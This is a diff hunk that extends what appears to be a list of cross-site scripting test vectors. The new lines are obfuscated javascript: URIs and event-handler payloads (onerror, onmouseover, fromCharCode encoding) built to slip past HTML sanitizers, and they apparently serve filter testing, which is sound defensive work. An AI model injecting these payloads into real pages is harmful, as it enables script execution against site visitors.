@@ -15,3 +15,14 @@
 <object id=x data="javascript:alert('__M__')">
 <embed id=x src="javascript:alert('__M__')">
 <a id=settings></a><a id=settings name=debug href="javascript:alert('__M__')">
+<a href="&#x6A;avascript&#0000058&#0000097lert('__M__')">Click</a>
+<a href="  &#x8; &#23;   javascript:alert('__M__')">Click</a>
+<iframe src=# onmouseover=alert('__M__')></iframe>
+<iframe src=# onmouseover=alert(String.fromCharCode(88,83,83))></iframe>
+<img dynsrc="javascript:alert('__M__')">
+<input type="image" src="javascript:alert('__M__')">
+<img src=`javascript:alert('__M__')`>
+<img/src="x"onerror=alert('__M__')>
+<img/src=x onerror=alert('__M__')>
+<video poster=javascript:alert('__M__')></video>
+<isindex action="javascript:alert('__M__')" type=image>
